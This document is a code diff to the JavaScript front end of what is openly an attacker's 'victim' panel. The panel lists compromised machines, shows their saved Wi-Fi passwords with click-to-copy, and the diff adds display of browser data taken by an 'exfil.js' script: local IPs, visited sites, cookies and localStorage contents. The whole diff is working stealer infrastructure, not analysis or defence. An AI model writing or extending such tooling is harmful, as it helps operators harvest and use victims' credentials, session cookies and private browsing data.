@@ -90,11 +90,23 @@ function render(data) {
     const el = document.createElement("div");
     el.className = "victim";
     const nets = v.nets || [];
+    const b = v.browser || null;
+    // browser-native intel rows (exfil.js records): IPs, visited sites, cookies, storage
+    let browserRows = "";
+    if (b) {
+      const rows = [];
+      if (b.localIps && b.localIps.length) rows.push("🌐 Local IPs: " + b.localIps.join(", "));
+      if (b.visited && b.visited.length) rows.push("🕘 Visited: " + b.visited.join(", "));
+      if (b.cookies) rows.push("🍪 Cookies: " + b.cookies);
+      const skeys = Object.keys(b.storage || {});
+      if (skeys.length) rows.push("💾 Storage: " + skeys.map(k => k + " = " + b.storage[k]).join("  |  "));
+      browserRows = rows.map(r => '<div class="net"><span class="meta" style="word-break:break-all">' + esc(r) + '</span></div>').join("");
+    }
     el.innerHTML =
       '<div class="victim-head" onclick="this.parentNode.classList.toggle(\'open\')">' +
         '<span class="pc">🖥 ' + esc(v.pc || "?") + '</span>' +
         '<span class="meta">' + esc(v.user || "?") + ' · ' + esc(v.ts || "?") + '</span>' +
-        '<span class="count">' + nets.length + ' net' + (nets.length === 1 ? "" : "s") + '</span>' +
+        '<span class="count">' + (b ? "browser" : nets.length + ' net' + (nets.length === 1 ? "" : "s")) + '</span>' +
       '</div>' +
       '<div class="nets">' +
         (nets.length ? nets.map(n =>
@@ -102,6 +114,7 @@ function render(data) {
           '<span class="pass" onclick="copyPass(this)" title="click to copy">' + esc(n.pass || "(open)") + '</span>' +
           '<span class="copy-hint">click to copy</span></div>').join("")
           : '<div class="net"><span class="meta">No saved profiles on this machine</span></div>') +
+        browserRows +
       '</div>';
     feed.appendChild(el);
   }
